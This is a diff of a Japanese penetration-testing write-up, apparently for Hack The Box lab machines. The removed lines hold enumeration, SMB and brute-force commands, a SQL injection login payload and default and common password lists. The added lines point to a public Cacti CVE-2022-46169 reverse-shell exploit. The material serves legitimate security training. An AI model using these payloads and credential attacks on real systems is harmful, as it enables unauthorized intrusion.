@@ -46,151 +46,21 @@ PORT   STATE SERVICE VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-## Enumulation
-
-
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ gobuster dir -u crocodile.htb -w ~/wordlist/common.txt                                     
-```
-
-### サブドメイン探索
-
-サブドメインが無いか探索する。
-サブドメインの辞書は[SecList]([https://github.com/danielmiessler/SecLists/blob/master/Discovery/DNS/subdomains-top1million-5000.txt](https://github.com/danielmiessler/SecLists/blob/master/Discovery/DNS/subdomains-top1million-5000.txt))  を使った。
-( #SecList  は辞書がたくさん入っているgithubリポジトリで便利)
- 
-```
-$ sudo wfuzz -w subdomains-top1million-110000.txt -c -f wfuzz-output.txt -u "horizontall.htb" -H "HOST:FUZZ.horizontall.htb" --hc 301                                                                                                                    1 ?
- /usr/lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled against Openssl. Wfuzz might not work correctly when fuzzing SSL sites. Check Wfuzz's documentation for more information.
-********************************************************
-* Wfuzz 3.1.0 - The Web Fuzzer                         *
-********************************************************
-
-Target: http://horizontall.htb/
-Total requests: 2
-
-====================================================================================================================================================
-ID           C.Time       Response   Lines      Word     Chars       Server                           Redirect                         Payload
-====================================================================================================================================================
-
-000000001:   0.687s       200        1 L        43 W     901 Ch      nginx/1.14.0 (Ubuntu)                                             "www"
-000000002:   0.694s       200        19 L       33 W     413 Ch      nginx/1.14.0 (Ubuntu)                                             "api-prod"
-
-Total time: 0.698018
-Processed Requests: 2
-Filtered Requests: 0
-Requests/sec.: 2.865252
-```
 
 ## Access
 
-### FTPに繋いでみる。
+アクセスしてみると、Cactiというサービスのログイン画面になっている。
 
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ ftp crocodile.htb                                                         
-```
-
-### MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
-```
-
-### RemoteDesctopに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
-```
-
-### SMBに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
-
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
-
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
-
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
-
-```
-
-### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
-
-```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
-```
-
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
+SQLiを試すが駄目だった。
 
 ### ソフトバージョンをもとに、github等で脆弱性まとめがないか
 
-### mfsconsole関連で攻撃方法がないか調べてみる。
+
+Cacti Version 1.2.22とのことで、調べてみると下記が見つかった
+RCEできるみたいだ。
+
+[FredBrave/CVE-2022-46169-CACTI-1.2.22: This is a exploit of CVE-2022-46169 to cacti 1.2.22. This exploit allows through an RCE to obtain a reverse shell on your computer. (github.com)](https://github.com/FredBrave/CVE-2022-46169-CACTI-1.2.22)
+
 
 ## Foothold
 ### Reverse shellを試してみる。
